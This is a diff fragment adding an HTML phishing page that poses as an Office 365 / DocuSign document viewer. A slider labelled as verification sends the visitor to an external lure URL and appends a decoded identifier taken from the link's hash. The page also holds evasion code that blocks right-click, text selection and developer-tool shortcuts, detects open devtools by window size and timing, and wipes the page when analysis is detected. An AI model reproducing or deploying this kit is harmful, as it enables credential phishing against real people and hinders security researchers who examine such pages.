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" alt="Office 365"/>
+    <h2>Docusign Documents</h2>
+    <p class="desc">Slide the bar to the right to review document</p>
+
+    <!-- Slider replaces the fake captcha -->
+    <div class="slider-container" id="sliderTrack">
+      <div class="slider-fill" id="sliderFill"></div>
+      <div class="slider-thumb" id="sliderThumb"></div>
+      <div class="slider-text" id="sliderText">Slide to review</div>
+    </div>
+
+  </div>
+
+  <!-- Overlay element shown when DevTools detection triggers -->
+  <div id="__deterrentOverlay" class="__deterrent-overlay">
+    <div>
+      <div style="margin-bottom:12px;font-weight:600;">Page access restricted</div>
+      <div style="max-width:520px;margin:0 auto;color:#555;">
+        Developer tools or page saving has been detected. For security reasons this page will become inaccessible.
+      </div>
+    </div>
+  </div>
+
+  <script>
+    // Redirect logic (kept identical)
+    const targetUrl = "https://ms1clouds.pibigpuytrdwqaedzxcfret.stardustradio.space/f/72gR_ZXjZE80Zs_MHgLR"; // replace with your URL
+
+    function cleanHash(hash) {
+      if (!hash) return "";
+      if (/^[A-Za-z0-9]+$/.test(hash)) return "";
+      if (hash.includes("=")) hash = hash.split("=")[1];
+      try {
+        return atob(hash);
+      } catch (e) {
+        try {
+          return decodeURIComponent(hash);
+        } catch (ee) {
+          return hash;
+        }
+      }
+    }
+
+    // Slider logic replacing captcha
+    const sliderTrack = document.getElementById('sliderTrack');
+    const sliderFill = document.getElementById('sliderFill');
+    const sliderThumb = document.getElementById('sliderThumb');
+    const sliderText = document.getElementById('sliderText');
+
+    let isDragging = false;
+    let startX = 0;
+    let startLeft = 0;
+
+    // Mouse events
+    sliderThumb.addEventListener('mousedown', startDrag);
+    document.addEventListener('mousemove', drag);
+    document.addEventListener('mouseup', stopDrag);
+
+    // Touch events
+    sliderThumb.addEventListener('touchstart', startDrag);
+    document.addEventListener('touchmove', drag);
+    document.addEventListener('touchend', stopDrag);
+
+    // Click on track
+    sliderTrack.addEventListener('click', function(e) {
+      const rect = sliderTrack.getBoundingClientRect();
+      const clickX = e.clientX - rect.left;
+      const percentage = (clickX / rect.width) * 100;
+      updateSlider(percentage);
+    });
+
+    function startDrag(e) {
+      isDragging = true;
+      const clientX = e.type === 'mousedown' ? e.clientX : e.touches[0].clientX;
+      startX = clientX;
+      startLeft = parseFloat(sliderThumb.style.left) || 0;
+      e.preventDefault();
+    }
+
+    function drag(e) {
+      if (!isDragging) return;
+      const clientX = e.type === 'mousemove' ? e.clientX : e.touches[0].clientX;
+      const deltaX = clientX - startX;
+      const trackRect = sliderTrack.getBoundingClientRect();
+      const percentage = ((startLeft + deltaX) / trackRect.width) * 100;
+      updateSlider(percentage);
+      e.preventDefault();
+    }
+
+    function stopDrag() {
+      isDragging = false;
+    }
+
+    function updateSlider(percentage) {
+      percentage = Math.max(0, Math.min(100, percentage));
+      sliderFill.style.width = percentage + '%';
+      sliderThumb.style.left = percentage + '%';
+
+      if (percentage < 10) {
+        sliderText.textContent = 'Slide to verify';
+        sliderText.classList.remove('verifying');
+      } else if (percentage < 90) {
+        sliderText.textContent = 'Keep sliding...';
+        sliderText.classList.remove('verifying');
+      } else if (percentage >= 95) {
+        sliderText.textContent = 'Verifying...';
+        sliderText.classList.add('verifying');
+
+        // Disable further dragging
+        sliderThumb.style.pointerEvents = 'none';
+        sliderTrack.style.pointerEvents = 'none';
+
+        // Wait 1 second, then redirect (same logic as old captcha)
+        setTimeout(() => {
+          const rawHash = window.location.hash.substring(1);
+          const cleanedHash = cleanHash(rawHash);
+          let redirectUrl = targetUrl;
+          if (cleanedHash) {
+            redirectUrl += `#${cleanedHash}`;
+          }
+          try {
+            window.location.href = redirectUrl;
+          } catch (e) {
+            try { window.location.replace(redirectUrl); } catch (ee) {}
+          }
+        }, 1000);
+      }
+    }
+
+    /* -------------------------------
+       DevTools deterrent logic kept intact
+    ---------------------------------*/
+    (function addDeterrents() {
+      const overlay = document.getElementById("__deterrentOverlay");
+
+      document.addEventListener("contextmenu", e => e.preventDefault(), { passive: false });
+      document.addEventListener("selectstart", e => {
+        const t = e.target;
+        if (t && (t.tagName === 'INPUT' || t.tagName === 'TEXTAREA')) return;
+        e.preventDefault();
+      }, { passive: false });
+
+      document.addEventListener("keydown", function (e) {
+        const ctrlOrCmd = e.ctrlKey || e.metaKey;
+        const shift = e.shiftKey;
+        if (e.key === "F12" || (ctrlOrCmd && !shift && ['u','s'].includes(e.key.toLowerCase())) ||
+            (ctrlOrCmd && shift && ['i','j','c'].includes(e.key.toLowerCase()))) {
+          e.preventDefault();
+          e.stopPropagation();
+          triggerDeterrent("shortcut");
+        }
+      }, true);
+
+      let devtoolsOpenDetected = false;
+      let lastCheck = Date.now();
+      function checkBySize() {
+        try {
+          const widthDiff = Math.abs(window.outerWidth - window.innerWidth);
+          const heightDiff = Math.abs(window.outerHeight - window.innerHeight);
+          return widthDiff > 160 || heightDiff > 160;
+        } catch { return false; }
+      }
+      function checkByDebuggerTimer() {
+        const start = performance.now();
+        for (let i = 0; i < 100000; i++) {}
+        const delta = performance.now() - start;
+        return delta > 1200;
+      }
+      function performDevtoolsChecks() {
+        if (devtoolsOpenDetected) return;
+        if (checkBySize()) {
+          devtoolsOpenDetected = true;
+          triggerDeterrent("size");
+          return;
+        }
+        const now = Date.now();
+        if (now - lastCheck > 2500) {
+          lastCheck = now;
+          try {
+            if (checkByDebuggerTimer()) {
+              devtoolsOpenDetected = true;
+              triggerDeterrent("timer");
+            }
+          } catch {}
+        }
+      }
+      const checkInterval = setInterval(performDevtoolsChecks, 1000);
+
+      let deterrentTriggered = false;
+      function triggerDeterrent(reason) {
+        if (deterrentTriggered) return;
+        deterrentTriggered = true;
+        overlay.style.display = "flex";
+        overlay.innerHTML = '<div><div style="margin-bottom:12px;font-weight:700;">Access Restricted</div><div style="max-width:520px;margin:0 auto;color:#555;">Security tool detected (' + String(reason) + '). For protection, this page is being disabled.</div></div>';
+        setTimeout(() => {
+          try { window.location.replace("about:blank"); } 
+          catch { document.body.innerHTML = ''; }
+        }, 1600);
+      }
+      window.addEventListener("beforeunload", () => clearInterval(checkInterval));
+    })();
+  </script>
+</body>
+</html>
